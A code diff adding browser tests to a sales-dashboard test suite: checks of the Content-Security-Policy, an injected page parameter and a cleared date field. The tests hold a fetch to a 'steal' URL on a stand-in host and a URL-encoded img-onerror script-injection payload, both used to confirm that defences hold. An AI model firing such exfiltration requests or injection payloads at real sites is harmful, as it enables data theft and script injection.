@@ -178,3 +178,35 @@ def test_phone_layout_fits_the_screen(browser, url):
         assert short == 0, f"{name}: {short} chart(s) squashed"
     assert errors == []
     ctx.close()
+
+
+# ---------------------------------------------------------------- security checks
+def test_security_policy_blocks_outside_connections(page):
+    """The Content-Security-Policy is present and the page cannot send data to another server."""
+    csp = page.evaluate("() => document.querySelector('meta[http-equiv=\"Content-Security-Policy\"]')?.content || ''")
+    assert "default-src 'self'" in csp and "connect-src 'self'" in csp and "object-src 'none'" in csp
+    blocked = page.evaluate("""async () => { try { await fetch('https://example.com/steal?x=1'); return false } catch (e) { return true } }""")
+    assert blocked, "an outside request was allowed"
+    page.errors.clear()   # the blocked request above logs a CSP error on purpose
+
+
+def test_malicious_page_parameter_is_ignored(browser, url):
+    pg = browser.new_page(viewport={"width": 1600, "height": 900})
+    errors = []
+    pg.on("pageerror", lambda e: errors.append(str(e)))
+    pg.goto(url + "?page=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E")
+    wait_ready(pg)
+    assert "Sales overview" in pg.locator(".pagetitle").inner_text()
+    assert pg.evaluate("() => document.querySelectorAll('img[src=\"x\"]').length") == 0
+    assert errors == []
+    pg.close()
+
+
+def test_cleared_or_malformed_date_is_ignored(page):
+    clear(page)
+    page.locator("nav.rail button").nth(0).click()
+    page.wait_for_timeout(2500)
+    before = kpi(page, 0)
+    page.locator(".range input").first.fill("")
+    page.wait_for_timeout(1500)
+    assert kpi(page, 0) == before and page.errors == []
